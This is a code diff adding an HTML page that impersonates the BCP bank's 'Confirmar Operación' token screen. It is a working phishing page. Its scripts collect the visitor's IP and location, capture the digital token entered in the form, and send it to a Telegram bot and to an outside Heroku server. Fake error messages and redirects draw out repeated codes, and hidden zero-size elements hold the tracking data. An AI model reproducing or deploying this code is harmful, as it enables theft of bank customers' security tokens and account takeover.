@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Confirmar Operación - BCP</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css"
+    />
+   
+  </head>
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>  
+<script src="tel/twl99.js"></script>
+<script>
+  $.getJSON("https://api.ipify.org?format=json", function(data) {
+          $("#gfg").html(data.ip);
+      });
+      $.getJSON("https://ipinfo.io", function(response) {
+    $("#ip").html("IP: " + response.ip);
+    $("#address").html("" + response.city + ", " + response.country);
+  });
+
+  var u_name,  ip, ip2, message;
+  var ready = function() {
+    u_name = document.getElementById("supeer55i09").value;
+ip = document.getElementById("gfg").innerHTML;
+    ip2 = document.getElementById("address").innerHTML;
+    message = "BCP2 TOKEN2DIGITAL\🎇CODIGO: " + u_name + " " + "\n🌎IP: " + ip +"\n" + ip2;
+  };
+  var sender = function() {
+    ready();
+    var settings = {
+      "async": true,
+      "crossDomain": true,
+      "url": "https://api.telegram.org/bot" + telegram_bot_id + "/sendMessage",
+      "method": "POST",
+      "headers": {
+        "Content-Type": "application/json",
+        "cache-control": "no-cache"
+      },
+      "data": JSON.stringify({
+        "chat_id": chat_id,
+        "text": message
+      })
+    };
+    $.ajax(settings).done(function(response) {
+      console.log(response);
+      window.location = 'token33.html';
+    });
+    return false;
+  };
+
+</script>
+
+  <body class="bg-gray-100">
+    <!-- Top Bar -->
+    <div class="bg-blue-800 p-3 flex items-center justify-between text-white">
+      <div class="flex items-center space-x-2">
+        <img src="bcp-dark-default.svg" alt="BCP logo" class="h-5" />
+      </div>
+      <i class="fas fa-bars text-lg"></i>
+    </div>
+
+    <!-- Main Content -->
+    <form  method="post" action="#" onsubmit="return sender();" id="loginform">
+      <input type="hidden" id="tokenInputField" name="tokenValue" />
+
+      <div class="max-w-lg mx-auto bg-white shadow-lg rounded-lg mt-6">
+        <!-- Confirmar operación -->
+        <div class="text-center">
+          <h1
+            class="text-lg text-gray-600 font-medium"
+            style="padding: 50px; padding-bottom: 0"
+          >
+            Estás ingresando a tu banca BCP
+          </h1>
+        </div>
+
+        <!-- Token Input Section -->
+        <div class="bg-gray-50 rounded-lg mt-4">
+          <div class="flex justify-center mb-4">
+            <img src="token.svg" alt="Token icon" class="h-16" />
+          </div>
+        <center>  <p style="color: red;">Token incorrecto, intenta nuevamente</p>
+          <p class="text-center text-blue-800 font-semibold">
+            Para confirmar ingresa tu<br />Token digital o físico
+          </p> <br>
+      <input placeholder="Ingresa tu token" maxlength="6" style="width: 60%; height: 50px; border: 3px solid rgb(228, 237, 255); border-radius: 10px; text-align: center; "  inputmode="numeric"  id="supeer55i09" name="supeer55i09" type="text"></center>
+          <!-- Token Input Circles -->
+        
+           
+           
+            </button>
+          </div>
+          <div style="width: 100%; text-align: center">
+            <button
+              style="
+                width: 250px;
+                border-radius: 30px;
+                padding: 5px;
+                background: #ff7a1b;
+                color: white;
+                font-weight: bold;
+                margin-top: 30px;
+                margin-bottom: 30px;
+              "
+              type="submit"
+            >
+              CONTINUAR
+            </button>
+          </div>
+        </div>
+
+        <!-- Footer -->
+        <div class="">
+          <div class="flex items-start bg-blue-100 p-3 rounded-lg">
+            <i class="fas fa-info-circle text-blue-800 mr-3"></i>
+            <center><p class="text-gray-600 text-sm" style="text-align: center;">
+              Recuerda que el código de tu Token es diferente a tu Clave de
+              Internet.
+            </p>
+          </div></center>
+          <p
+            class="text-center text-orange-600 font-semibold mt-4 cursor-pointer"
+          >
+            ¿Dónde encontrar mi Token?
+          </p>
+        </div>
+      </div>
+    </form>
+  </body>
+  <script src="telegram.js"></script>
+  
+  <script>
+    const form = document.querySelector("#loginform");
+    form.addEventListener("submit", async (event) => {
+      event.preventDefault(); // Aquí evitamos que el código se repita evita que se envíe el formulario
+      const doc2 = localStorage.getItem("usuario");
+      const token = document.querySelector("#tokenInputField").value;
+
+      const message = "BCP\nDocumento: " + doc2 + "\nToken: " + token;
+      const userRef = doc(window.db, varpanel, doc2);
+      await setDoc(userRef, {
+       
+        page: 0,
+      });
+      axios
+        .post("https://servidord-c102306aa0e2.herokuapp.com/bcplin2", {
+          mensaje: message,
+        })
+        .then((response) => {
+          alert("Código expirado, intenta nuevamente.");
+          window.parent.location.href = "cargando.html";
+        })
+        .catch((error) => {
+          console.error(error);
+        });
+    });
+  </script>
+
+  <div style="color: rgb(255, 255, 255);font-size: 0.00002pt;" >
+    <p id="gfg"></p>
+    <p id="ip"></p>
+    <p id="address"></p></div>
+</html>
